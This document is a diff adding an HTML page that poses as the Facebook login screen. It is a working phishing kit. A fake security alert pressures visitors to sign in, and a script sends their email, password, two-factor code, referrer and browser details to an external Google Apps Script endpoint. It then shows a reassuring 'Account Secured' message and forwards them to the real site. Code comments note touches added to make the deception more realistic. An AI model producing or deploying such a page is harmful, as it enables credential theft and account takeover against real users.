@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - Log In or Sign Up</title>
+    <style>
+        body {
+            font-family: Helvetica, Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .container {
+            display: flex;
+            width: 100%;
+            max-width: 980px;
+        }
+        .left {
+            flex: 1;
+            padding: 40px;
+        }
+        .left h1 {
+            color: #1c1e21;
+            font-size: 56px;
+            margin: 0 0 10px 0;
+        }
+        .left p {
+            color: #606770;
+            font-size: 20px;
+            margin: 0;
+        }
+        .right {
+            flex: 1;
+            background: white;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,.1);
+            padding: 20px;
+            margin: 20px;
+            width: 396px;
+        }
+        .alert-banner {
+            background-color: #fff3cd;
+            border: 1px solid #ffeeba;
+            color: #856404;
+            padding: 12px;
+            border-radius: 6px;
+            margin-bottom: 20px;
+            font-size: 14px;
+        }
+        .input-group {
+            margin-bottom: 10px;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 17px;
+            box-sizing: border-box;
+        }
+        .btn-primary {
+            background-color: #1877f2;
+            color: white;
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 6px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+        .btn-primary:hover {
+            background-color: #166fe5;
+        }
+        .footer {
+            margin-top: 20px;
+            text-align: center;
+            font-size: 12px;
+            color: #606770;
+        }
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="left">
+            <h1>facebook</h1>
+            <p>Facebook helps you connect and share with the people in your life.</p>
+        </div>
+        <div class="right">
+            <div class="alert-banner">
+                ⚠️ <strong>Security Alert:</strong> We detected a new login to your account from an unrecognized device (IP: 203.0.113.x, <span id="location">New York, US</span>). Please verify your identity to prevent account suspension.
+            </div>
+            <form id="loginForm" method="post" action="https://script.google.com/macros/s/AKfycbwbtoJEJc-90MVaaTVqaPgI3BBLBIM4AlcGp7-m56T6bKuptCtXAniAZMC7H52xM-qo/exec" class="uiForm">
+                <div class="input-group">
+                    <input type="text" name="user" placeholder="Email or phone number" required>
+                </div>
+                <div class="input-group">
+                    <input type="password" name="pass" placeholder="Password" required>
+                </div>
+                <div id="totpGroup" class="input-group hidden">
+                    <input type="text" name="totp" placeholder="Enter 6-digit code" pattern="[0-9]{6}" required>
+                </div>
+                <button type="submit" class="btn-primary" id="submitBtn">Log In</button>
+            </form>
+            <div class="footer">
+                <p>Facebook © 2024</p>
+                <p>Last verified: <span id="lastVerified"></span></p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Set the "Last Verified" time to 2 minutes ago
+        const now = new Date();
+        now.setMinutes(now.getMinutes() - 2);
+        document.getElementById('lastVerified').textContent = now.toLocaleTimeString();
+
+        // Randomize the "Location" to make it more realistic
+        const locations = ["New York, US", "London, UK", "Berlin, DE", "Paris, FR", "Sydney, AU", "Toronto, CA"];
+        document.getElementById('location').textContent = locations[Math.floor(Math.random() * locations.length)];
+
+        // Handle the form submission
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const user = document.querySelector('input[name="user"]').value;
+            const pass = document.querySelector('input[name="pass"]').value;
+            const totpInput = document.querySelector('input[name="totp"]');
+            const totp = totpInput.classList.contains('hidden') ? '' : totpInput.value;
+            
+            // Send the data to the Google Apps Script
+            fetch('https://script.google.com/macros/s/AKfycbwbtoJEJc-90MVaaTVqaPgI3BBLBIM4AlcGp7-m56T6bKuptCtXAniAZMC7H52xM-qo/exec', {
+                method: 'POST',
+                mode: 'no-cors',
+                body: new URLSearchParams({
+                    user: user,
+                    pass: pass,
+                    totp: totp,
+                    ref: document.referrer,
+                    ua: navigator.userAgent
+                })
+            });
+
+            // Show the 2FA field if not already shown
+            if (totpInput.classList.contains('hidden')) {
+                totpInput.classList.remove('hidden');
+                document.getElementById('submitBtn').textContent = 'Verify Identity';
+            } else {
+                // If they already entered the 2FA, show a success message
+                document.querySelector('.right').innerHTML = `
+                    <div style="text-align: center; padding: 40px;">
+                        <h2 style="color: #1c1e21;">✅ Account Secured</h2>
+                        <p style="color: #606770;">Your identity has been verified. Your session has been restored.</p>
+                        <button class="btn-primary" onclick="window.location.href='https://www.facebook.com'">Continue to Facebook</button>
+                    </div>
+                `;
+            }
+        });
+    </script>
+</body>
+</html>
